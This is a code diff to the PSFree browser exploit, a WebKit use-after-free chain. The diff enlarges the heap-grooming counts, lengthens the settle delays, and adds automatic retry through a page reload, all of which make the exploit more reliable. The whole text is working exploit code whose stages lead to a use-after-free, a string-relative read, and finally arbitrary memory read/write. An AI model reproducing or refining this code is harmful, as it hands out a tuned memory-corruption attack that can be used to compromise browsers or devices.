@@ -626,7 +626,7 @@ class BufferView extends Uint8Array {
   }
 }
 
-const num_reuses = 0x300;
+const num_reuses = 0x1000;
 
 var ssv_len;
 
@@ -853,8 +853,8 @@ function make_ssv_data(ssv_buf, view, view_p, addr, size) {
 // PSFREE STAGE1 PREPARE UAF =====================================================================
 //================================================================================================
 function prepare_uaf() {
-  const num_fsets = 0x180;
-  const num_spaces = 0x40;
+  const num_fsets = 0x200;
+  const num_spaces = 0x80;
   const fsets = [];
   const indices = [];
   const rows = ','.repeat(ssv_len / 8 - 2);
@@ -947,7 +947,7 @@ async function uaf_ssv(fsets, index, index2) {
     // free the SerializedScriptValue's neighbors and thus free the
     // SmallLine where it resides
     const fset_idx = is_input ? index : index2;
-    const num_adjs = 8;
+    const num_adjs = 32;
     for (var i = fset_idx - num_adjs / 2; i < fset_idx + num_adjs / 2; i++) {
       fsets[i].rows = '';
       fsets[i].cols = '';
@@ -1241,22 +1241,25 @@ async function doPSFreeExploit() {
   window.log("Starting PSFree Exploit...");
   try {
     window.log("PSFree STAGE 1/3: UAF SSV");
-    await sleep(50); // Wait 50ms
+    await sleep(150); // Allow heap to settle before UAF
     const [fsets, indices] = prepare_uaf();
     const [view, [view2, pop]] = await uaf_ssv(fsets, indices[1], indices[0]);
     window.log("PSFree STAGE 2/3: Get String Relative Read Primitive");
-    await sleep(50); // Wait 50ms
+    await sleep(50);
     const rdr = await make_rdr(view);
     for (const fset of fsets) {
       fset.rows = '';
       fset.cols = '';
     }
     window.log("PSFree STAGE 3/3: Achieve Arbitrary Read/Write Primitive");
-    await sleep(50); // Wait 50ms
+    await sleep(50);
     await make_arw(rdr, view2, pop);
     window.log("Achieved Arbitrary R/W\n");
   } catch (error) {
-    window.log("An error occured during PSFree\nPlease refresh page and try again...\nError definition: " + error, "red");
+    window.log("An error occured during PSFree\nError definition: " + error, "red");
+    window.log("Retrying automatically in 2 seconds...", "orange");
+    await sleep(2000);
+    location.reload();
     return 0;
   }
   return 1;
